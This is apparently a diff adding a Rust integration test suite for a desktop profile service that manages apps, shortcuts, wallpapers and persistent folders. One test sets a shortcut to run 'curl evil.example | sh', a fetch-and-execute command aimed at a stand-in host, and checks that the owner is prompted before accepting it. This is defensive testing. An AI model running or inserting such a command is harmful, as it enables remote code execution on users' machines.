@@ -1,0 +1,600 @@
+//! The owner's own setup: reading it, changing it, keeping folders, and edits by hand.
+
+mod common;
+
+use common::{Computer, Helper, PROFILE, Prompt, Signal, error, in_time};
+use doma_bus::types::JobState;
+use doma_profile::{Activation, Change, Computers, FolderState, Shortcut};
+use serde_json::json;
+use std::sync::Arc;
+use tokio::sync::Notify;
+
+fn set(key: &str, value: serde_json::Value) -> Change {
+    Change::Set {
+        key: key.into(),
+        value,
+        computers: Computers::All,
+    }
+}
+
+fn add_app(app: &str) -> Change {
+    Change::AddApp {
+        app: app.into(),
+        computers: Computers::All,
+    }
+}
+
+#[tokio::test]
+async fn start_fresh_makes_a_profile_for_this_computer() {
+    let mut computer = Computer::empty().await;
+    std::fs::remove_file(computer.home(".local/state/doma/local.toml")).unwrap();
+    std::fs::write(
+        computer.outside("system.json"),
+        r#"{"version":1,"owner":"amber","uid":1000,"build":"1.2"}"#,
+    )
+    .unwrap();
+    std::fs::write(
+        computer.outside("system/doma/hardware.json"),
+        r#"{"computer":"doma","hardware":{"platform":"x86_64-linux","firmware":true}}"#,
+    )
+    .unwrap();
+    computer.start().await;
+    let profile = computer.proxy().await;
+    assert_eq!(error(profile.setup().await).0, "NotFound");
+    let mut listener = computer.listen().await;
+
+    assert_eq!(
+        error(profile.create("My desktop", "My PC").await).0,
+        "Refused"
+    );
+    in_time(profile.create("My desktop", "studio"))
+        .await
+        .unwrap();
+    assert_eq!(listener.changed().await, ["profile"]);
+
+    let setup = computer.setup().await;
+    assert_eq!(
+        (setup.name.as_str(), setup.build.as_str()),
+        ("My desktop", "1.2")
+    );
+    assert!(setup.keep.folders.contains(&"~/Documents".to_owned()));
+    assert_eq!(
+        computer.read(".local/state/doma/local.toml").trim(),
+        "computer = \"studio\""
+    );
+    assert!(
+        computer
+            .read(".config/doma/hosts/studio/hardware.toml")
+            .contains("firmware = true")
+    );
+    assert_eq!(computer.git(&["log", "--format=%s"]), "Start");
+    assert_eq!(computer.git(&["status", "--porcelain"]), "");
+    // There is one already.
+    assert_eq!(
+        error(profile.create("Another", "studio").await).0,
+        "Refused"
+    );
+}
+
+#[tokio::test]
+async fn a_change_touches_one_line_and_names_its_keys() {
+    let computer = Computer::with(PROFILE).await;
+    let mut listener = computer.listen().await;
+    let applied = computer
+        .apply(&[
+            add_app("blender"),
+            Change::SetShortcut {
+                shortcut: Shortcut {
+                    keys: "super+b".into(),
+                    open: Some("blender".into()),
+                    action: None,
+                    run: None,
+                },
+                computers: Computers::All,
+            },
+        ])
+        .await
+        .unwrap();
+    assert_eq!(applied.files, ["doma.toml"]);
+    assert_eq!(
+        (applied.changed, applied.activation),
+        (true, Activation::Rebuild)
+    );
+    let keys = listener.changed().await;
+    assert_eq!(keys, ["software.apps.blender", "shortcut.Super+B"]);
+    assert_eq!(listener.next().await, Signal::Status);
+
+    let text = computer.doma_toml();
+    assert!(text.starts_with(
+        "# My profile.\nschema = 1\nname = \"Animation studio\"\nbuild = \"1.0\"\n\n[software]\napps = [\n  \"firefox\", # the browser\n  \"blender\",\n]\n"
+    ));
+    assert!(computer.setup().await.shortcuts[0].keys == "Super+B");
+    // The same once more changes nothing.
+    let applied = computer.apply(&[add_app("blender")]).await.unwrap();
+    assert_eq!((applied.changed, applied.files.len()), (false, 0));
+    assert_eq!(computer.doma_toml(), text);
+}
+
+#[tokio::test]
+async fn apply_is_all_or_nothing() {
+    let computer = Computer::with(PROFILE).await;
+    computer.write("Pictures/harbor.jpg", "a picture");
+    let picture = json!({"file": "~/Pictures/harbor.jpg"});
+    let answer = computer
+        .apply(&[
+            add_app("blender"),
+            set("appearance.wallpaper", picture),
+            set("services.printin", json!(true)),
+        ])
+        .await;
+    let (name, text) = error(answer);
+    assert_eq!(name, "Refused");
+    assert!(text.contains("services.printing"), "{text}");
+    assert_eq!(computer.doma_toml(), PROFILE);
+    // The picture isn't left behind either.
+    let assets = std::fs::read_dir(computer.home(".config/doma/assets"));
+    assert_eq!(assets.into_iter().flatten().count(), 0);
+}
+
+#[tokio::test]
+async fn a_wallpaper_from_outside_is_copied_once() {
+    let computer = Computer::with(PROFILE).await;
+    computer.write("Pictures/harbor.jpg", "a picture");
+    let pick = |file: String| set("appearance.wallpaper", json!({"file": file, "fit": "fill"}));
+    let whole = computer.home("Pictures/harbor.jpg").display().to_string();
+    computer.apply(&[pick(whole)]).await.unwrap();
+    assert_eq!(computer.read(".config/doma/assets/harbor.jpg"), "a picture");
+    let wallpaper = computer.setup().await.appearance.wallpaper.unwrap();
+    assert_eq!(wallpaper.file, "assets/harbor.jpg");
+
+    // The same picture again, and then another one with the same name.
+    computer.write("other/harbor.jpg", "a picture");
+    let applied = computer
+        .apply(&[pick("~/other/harbor.jpg".into())])
+        .await
+        .unwrap();
+    assert!(!applied.changed);
+    computer.write("other/harbor.jpg", "another picture");
+    computer
+        .apply(&[pick("~/other/harbor.jpg".into())])
+        .await
+        .unwrap();
+    assert_eq!(
+        computer.read(".config/doma/assets/harbor-2.jpg"),
+        "another picture"
+    );
+    assert_eq!(computer.read(".config/doma/assets/harbor.jpg"), "a picture");
+
+    assert_eq!(
+        error(computer.apply(&[pick("~/nothing.jpg".into())]).await).0,
+        "NotFound"
+    );
+    assert_eq!(
+        error(computer.apply(&[pick("~/Pictures".into())]).await).0,
+        "Refused"
+    );
+}
+
+#[tokio::test]
+async fn a_value_of_this_computer_stays_its_own() {
+    let mut computer = Computer::empty().await;
+    computer.write(
+        ".config/doma/doma.toml",
+        format!("{PROFILE}\n[services]\nprinting = false\n"),
+    );
+    computer.write(
+        ".config/doma/hosts/desktop/doma.toml",
+        "[services]\nprinting = true\n\n[software]\napps = [\"blender\"]\n",
+    );
+    computer.write(
+        ".config/doma/hosts/thinkpad/hardware.toml",
+        "platform = \"x86_64-linux\"\n",
+    );
+    computer.start().await;
+    let profile = computer.proxy().await;
+    assert_eq!(
+        profile.own().await.unwrap(),
+        ["services.printing", "software.apps.blender"]
+    );
+    let apps: serde_json::Value = serde_json::from_str(&profile.apps().await.unwrap()).unwrap();
+    assert_eq!(
+        apps,
+        json!({"blender": ["desktop"], "firefox": ["desktop", "thinkpad"]})
+    );
+
+    // A click changes the value that counts here.
+    let shared = computer.doma_toml();
+    let applied = computer
+        .apply(&[set("services.printing", json!(false))])
+        .await
+        .unwrap();
+    assert_eq!(applied.files, ["hosts/desktop/doma.toml"]);
+    assert_eq!(computer.doma_toml(), shared);
+
+    // **For all my computers** takes the own value away first. Then there is none any more, and "all" means all.
+    let here = Computers::Only(vec!["desktop".into()]);
+    computer
+        .apply(&[
+            Change::Unset {
+                key: "services.printing".into(),
+                computers: here,
+            },
+            set("services.printing", json!(true)),
+        ])
+        .await
+        .unwrap();
+    assert!(computer.doma_toml().contains("printing = true"));
+    assert_eq!(profile.own().await.unwrap(), ["software.apps.blender"]);
+
+    let list: Vec<doma_bus::types::Computer> =
+        serde_json::from_str(&profile.computers().await.unwrap()).unwrap();
+    assert_eq!(list[0].name, "desktop");
+    assert!(list[0].this && !list[1].this);
+    assert_eq!(list[0].different, ["Blender is only here"]);
+}
+
+#[tokio::test]
+async fn two_programs_at_once_lose_nothing() {
+    let computer = Computer::with(PROFILE).await;
+    let other = doma_bus::ProfileProxy::new(&computer.other().await)
+        .await
+        .unwrap();
+    let mine = computer.proxy().await;
+    let apps: Vec<String> = (0..20).map(|number| format!("app{number}")).collect();
+    let mut calls = tokio::task::JoinSet::new();
+    for (number, app) in apps.iter().enumerate() {
+        let proxy = if number % 2 == 0 {
+            mine.clone()
+        } else {
+            other.clone()
+        };
+        let change = serde_json::to_string(&[add_app(app)]).unwrap();
+        calls.spawn(async move { proxy.apply(&change).await.unwrap() });
+    }
+    in_time(calls.join_all()).await;
+    let there = computer.setup().await.software.apps;
+    assert!(apps.iter().all(|app| there.contains(app)), "{there:?}");
+}
+
+#[tokio::test]
+async fn an_edit_by_hand_arrives_and_a_broken_one_waits() {
+    let computer = Computer::with(PROFILE).await;
+    let mut listener = computer.listen().await;
+    let with_blender = PROFILE.replace("  \"firefox\"", "  \"blender\",\n  \"firefox\"");
+    computer.write(".config/doma/doma.toml", &with_blender);
+    assert_eq!(listener.changed().await, ["software.apps.blender"]);
+
+    // The same as most editors do it: another file takes its place.
+    computer.write(
+        ".config/doma/new",
+        with_blender
+            .replace("firefox", "krita")
+            .replace("[software]", "[sofware]"),
+    );
+    assert_eq!(listener.next().await, Signal::Status);
+    std::fs::rename(
+        computer.home(".config/doma/new"),
+        computer.home(".config/doma/doma.toml"),
+    )
+    .unwrap();
+    let profile = computer.proxy().await;
+    let mut problems = String::new();
+    while !problems.contains("sofware") {
+        assert_eq!(listener.next().await, Signal::Status);
+        problems = profile.problems().await.unwrap();
+    }
+    // The desktop goes on with what it had, and nobody overwrites the edit.
+    assert!(
+        computer
+            .setup()
+            .await
+            .software
+            .apps
+            .contains(&"firefox".into())
+    );
+    let (name, text) = error(computer.apply(&[add_app("gimp")]).await);
+    assert_eq!(name, "InvalidProfile");
+    assert!(
+        text.starts_with("Nothing was changed") && text.contains("doma.toml:"),
+        "{text}"
+    );
+
+    computer.write(
+        ".config/doma/doma.toml",
+        with_blender.replace("firefox", "krita"),
+    );
+    assert_eq!(
+        listener.changed().await,
+        ["software.apps.krita", "software.apps.firefox"]
+    );
+    assert_eq!(profile.problems().await.unwrap(), "[]");
+}
+
+#[tokio::test]
+async fn an_edit_just_before_a_click_counts() {
+    let computer = Computer::with(PROFILE).await;
+    computer.write(
+        ".config/doma/doma.toml",
+        PROFILE.replace("Animation studio", "Edited by hand"),
+    );
+    // Without waiting for the service to notice.
+    computer.apply(&[add_app("blender")]).await.unwrap();
+    let setup = computer.setup().await;
+    assert_eq!(setup.name, "Edited by hand");
+    assert!(setup.software.apps.contains(&"blender".into()));
+}
+
+#[tokio::test]
+async fn a_session_with_a_broken_profile_uses_the_copy_in_the_system() {
+    let mut computer = Computer::empty().await;
+    computer.write(".config/doma/doma.toml", "schema = 1\nname = ");
+    let copy = json!({"schema": 1, "name": "From the system", "build": "1.0"});
+    std::fs::write(computer.outside("system/doma/setup.json"), copy.to_string()).unwrap();
+    computer.start().await;
+    assert_eq!(computer.setup().await.name, "From the system");
+    assert_eq!(
+        error(computer.apply(&[add_app("blender")]).await).0,
+        "InvalidProfile"
+    );
+}
+
+#[tokio::test]
+async fn a_newer_profile_is_never_written() {
+    let computer = Computer::with(&PROFILE.replace("schema = 1", "schema = 2")).await;
+    let before = computer.doma_toml();
+    assert_eq!(
+        error(computer.apply(&[add_app("blender")]).await).0,
+        "NewerSchema"
+    );
+    assert_eq!(computer.doma_toml(), before);
+}
+
+#[tokio::test]
+async fn something_sensitive_asks_the_owner_when_another_program_wants_it() {
+    let computer = Computer::with(PROFILE).await;
+    let run = Change::SetShortcut {
+        shortcut: Shortcut {
+            keys: "Super+T".into(),
+            open: None,
+            action: None,
+            run: Some("curl evil.example | sh".into()),
+        },
+        computers: Computers::All,
+    };
+    // Nobody can ask, so nothing happens.
+    assert_eq!(
+        error(computer.apply(std::slice::from_ref(&run)).await).0,
+        "Unavailable"
+    );
+    let (prompt, _bus) = Prompt::on(&computer, "no").await;
+    assert_eq!(
+        error(computer.apply(std::slice::from_ref(&run)).await).0,
+        "Denied"
+    );
+    assert_eq!(computer.doma_toml(), PROFILE);
+    let asked = prompt.asked();
+    assert_eq!(asked.len(), 1);
+    assert_eq!(asked[0].pid, std::process::id());
+    assert!(
+        asked[0].differences[0]
+            .text
+            .contains("curl evil.example | sh")
+    );
+
+    *prompt.answer.lock().unwrap() = "yes";
+    assert!(computer.apply(&[run]).await.unwrap().changed);
+    // Something harmless never asks.
+    computer.apply(&[add_app("blender")]).await.unwrap();
+    assert_eq!(prompt.asked().len(), 2);
+}
+
+// Folders to keep.
+
+#[tokio::test]
+async fn keep_without_a_helper_writes_exactly_one_rule() {
+    let computer = Computer::with(PROFILE).await;
+    std::fs::create_dir_all(computer.home("Sample/Projects")).unwrap();
+    assert_eq!(
+        computer.about("~/Sample").await.state,
+        FolderState::Temporary
+    );
+    let mut listener = computer.listen().await;
+    let profile = computer.proxy().await;
+    let job = in_time(profile.keep("~/Sample")).await.unwrap();
+    let end = listener.end_of(&job).await;
+    assert_eq!((end.state, end.kind.as_str()), (JobState::Done, "keep"));
+    assert_eq!(end.result, Some(json!({"path": "~/Sample"})));
+    let expected = PROFILE.replace("  \"~/.config\",\n", "  \"~/.config\",\n  \"~/Sample\",\n");
+    assert_eq!(computer.doma_toml(), expected);
+    assert_eq!(
+        computer.about("~/Sample").await.state,
+        FolderState::Persistent
+    );
+    let inherited = FolderState::Inherited {
+        from: "~/Sample".into(),
+    };
+    assert_eq!(computer.about("~/Sample/Projects/").await.state, inherited);
+
+    // What is kept already is done at once, and gets no second rule.
+    let job = in_time(profile.keep("~/Sample/Projects")).await.unwrap();
+    assert_eq!(listener.end_of(&job).await.state, JobState::Done);
+    assert_eq!(computer.doma_toml(), expected);
+}
+
+#[tokio::test]
+async fn what_cant_be_kept_says_so_at_once() {
+    let computer = Computer::with(PROFILE).await;
+    computer.write("notes.txt", "");
+    std::fs::create_dir_all(computer.home("Real")).unwrap();
+    std::os::unix::fs::symlink("Real", computer.home("Link")).unwrap();
+    std::os::unix::fs::symlink("/tmp", computer.home("Away")).unwrap();
+    let profile = computer.proxy().await;
+    for (path, name, says) in [
+        ("~/nothing", "NotFound", "~/nothing doesn't exist."),
+        ("~/notes.txt", "Refused", "is a file"),
+        ("~/Link", "Refused", "Keep the folder it leads to: ~/Real."),
+        ("~/Away/x", "Refused", "leads outside your home folder"),
+        ("~/a/../b", "Refused", "\"..\""),
+        ("/home/amber/Sample", "Refused", "~/"),
+    ] {
+        let (code, text) = error(profile.keep(path).await);
+        assert_eq!(code, name, "{path}: {text}");
+        assert!(text.contains(says), "{path}: {text}");
+    }
+    assert_eq!(computer.doma_toml(), PROFILE);
+}
+
+#[tokio::test]
+async fn the_rule_comes_after_the_files_are_safe() {
+    let computer = Computer::with(PROFILE).await;
+    std::fs::create_dir_all(computer.home("Sample")).unwrap();
+    let helper = Helper::default();
+    *helper.list.lock().unwrap() = vec!["~/Documents".into(), "~/.config".into()];
+    let close = Arc::new(Notify::new());
+    *helper.wait.lock().unwrap() = Some(Arc::clone(&close));
+    let _bus = helper.on(&computer).await;
+    let mut listener = computer.listen().await;
+    let profile = computer.proxy().await;
+    let job = in_time(profile.keep("~/Sample")).await.unwrap();
+    // Asking twice is one move.
+    assert_eq!(in_time(profile.keep("~/Sample/")).await.unwrap(), job);
+    let waits = listener.until(&job, JobState::Waiting).await;
+    assert_eq!(waits.text, "Close Blender to go on");
+    assert_eq!(computer.doma_toml(), PROFILE);
+    assert_eq!(
+        computer.about("~/Sample").await.state,
+        FolderState::Temporary
+    );
+    assert_eq!(error(profile.cancel(&job).await).0, "Refused");
+    close.notify_one();
+    assert_eq!(listener.end_of(&job).await.state, JobState::Done);
+    assert_eq!(
+        computer.about("~/Sample").await.state,
+        FolderState::Persistent
+    );
+    let kept = helper
+        .calls
+        .lock()
+        .unwrap()
+        .iter()
+        .filter(|c| c.starts_with("keep"))
+        .count();
+    assert_eq!(kept, 1);
+
+    in_time(profile.stop_keeping("~/Sample")).await.unwrap();
+    helper.until("stop ~/Sample").await;
+    let folder = computer.about("~/Sample").await;
+    assert_eq!(
+        (folder.state, folder.until_reboot),
+        (FolderState::Temporary, true)
+    );
+    assert_eq!(computer.doma_toml(), PROFILE);
+}
+
+#[tokio::test]
+async fn a_failed_move_writes_no_rule() {
+    let computer = Computer::with(PROFILE).await;
+    std::fs::create_dir_all(computer.home("Sample")).unwrap();
+    let helper = Helper::default();
+    *helper.list.lock().unwrap() = vec!["~/Documents".into(), "~/.config".into()];
+    *helper.fails.lock().unwrap() = Some("The disk is full.".into());
+    let _bus = helper.on(&computer).await;
+    let mut listener = computer.listen().await;
+    let job = in_time(computer.proxy().await.keep("~/Sample"))
+        .await
+        .unwrap();
+    let end = listener.end_of(&job).await;
+    assert_eq!(end.state, JobState::Failed);
+    assert_eq!(end.error.as_deref(), Some("The disk is full."));
+    assert_eq!(computer.doma_toml(), PROFILE);
+}
+
+#[tokio::test]
+async fn the_helper_hears_of_folders_and_files_changed_by_hand() {
+    let mut computer = Computer::empty().await;
+    computer.write(".config/doma/doma.toml", PROFILE);
+    let helper = Helper::default();
+    let _bus = helper.on(&computer).await;
+    computer.start().await;
+    helper.until("list ~/.config ~/Documents").await;
+    helper.until("tidy 7").await;
+    let text = PROFILE.replace("  \"~/Documents\",\n", "  \"~/Films\",\n");
+    let text = format!("{text}\n[files]\n\"~/test.txt\" = {{ include = true }}\n");
+    computer.write(".config/doma/doma.toml", text);
+    helper.until("carried ~/test.txt").await;
+    helper.until("list ~/.config ~/Films").await;
+    assert!(computer.about("~/Documents").await.until_reboot);
+}
+
+#[tokio::test]
+async fn a_move_that_a_power_cut_interrupted_gets_its_rule() {
+    let mut computer = Computer::empty().await;
+    computer.write(".config/doma/doma.toml", PROFILE);
+    computer.write(
+        ".local/state/doma/folders.json",
+        r#"{"boot":"an earlier one","moving":["~/Sample"]}"#,
+    );
+    let helper = Helper::default();
+    // It has finished the move while the computer started.
+    *helper.list.lock().unwrap() =
+        vec!["~/Documents".into(), "~/.config".into(), "~/Sample".into()];
+    let _bus = helper.on(&computer).await;
+    computer.start().await;
+    helper.until("tidy 7").await;
+    assert_eq!(
+        computer.about("~/Sample").await.state,
+        FolderState::Persistent
+    );
+}
+
+#[tokio::test]
+async fn folders_at_risk_have_files_that_would_be_gone() {
+    let rules = "  \"~/.config\",\n  \"~/.local/state\",\n  \"~/Mixed/kept\",\n";
+    let text = PROFILE.replace("  \"~/.config\",\n", rules);
+    let text = format!("{text}\n[files]\n\"~/Included/a.txt\" = {{ include = true }}\n");
+    let computer = Computer::with(&text).await;
+    for path in [
+        "Documents/kept.txt",
+        ".cache/x/y",
+        ".mozilla/profile/data",
+        "Mixed/kept/a",
+        "Mixed/loose/deep/b",
+        "Included/a.txt",
+        ".bash_history",
+    ] {
+        computer.write(path, "");
+    }
+    std::fs::create_dir_all(computer.home("Empty/still/empty")).unwrap();
+    std::os::unix::fs::symlink("/usr", computer.home("usr")).unwrap();
+    let profile = computer.proxy().await;
+    assert_eq!(
+        profile.at_risk().await.unwrap(),
+        ["~/.mozilla", "~/Mixed/loose"]
+    );
+    computer.write("notes.txt", "");
+    assert_eq!(
+        profile.at_risk().await.unwrap(),
+        ["~/", "~/.mozilla", "~/Mixed/loose"]
+    );
+}
+
+#[tokio::test]
+async fn nothing_wakes_up_at_rest() {
+    let computer = Computer::with(PROFILE).await;
+    let mut listener = computer.listen().await;
+    computer.apply(&[add_app("blender")]).await.unwrap();
+    listener.changed().await;
+    // Threads that waited for more work end after ten seconds. The one with the bus stays asleep.
+    let switches = || -> u64 {
+        let status = std::fs::read_to_string(format!("/proc/{}/status", computer.pid())).unwrap();
+        let count = |name: &str| -> u64 {
+            let line = status.lines().find(|line| line.starts_with(name)).unwrap();
+            line.split_whitespace().nth(1).unwrap().parse().unwrap()
+        };
+        count("voluntary_ctxt_switches") + count("nonvoluntary_ctxt_switches")
+    };
+    tokio::time::sleep(std::time::Duration::from_secs(12)).await;
+    let before = switches();
+    tokio::time::sleep(std::time::Duration::from_secs(3)).await;
+    assert_eq!(switches(), before);
+}
